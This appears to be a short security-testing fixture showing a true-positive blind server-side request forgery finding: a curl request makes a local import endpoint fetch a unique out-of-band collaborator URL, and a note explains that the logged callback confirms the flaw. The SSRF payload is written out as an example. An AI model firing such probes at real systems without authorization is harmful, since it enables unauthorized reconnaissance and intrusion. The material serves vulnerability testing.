@@ -1,0 +1,10 @@
+$ curl -si -X POST 'http://127.0.0.1:8099/import' --data 'url=http://k9z2q7token.oob.test/probe'
+HTTP/1.1 200 OK
+Content-Type: application/json
+
+{"status": "queued"}
+
+--- TP SHAPE ---
+The response is benign, but the out-of-band collaborator captured the server-side fetch (see
+collaborator.log): a DNS resolution and an HTTP GET /probe for the unique token, sourced from the
+target's egress IP. Attributable OOB callback => confirmed blind SSRF.
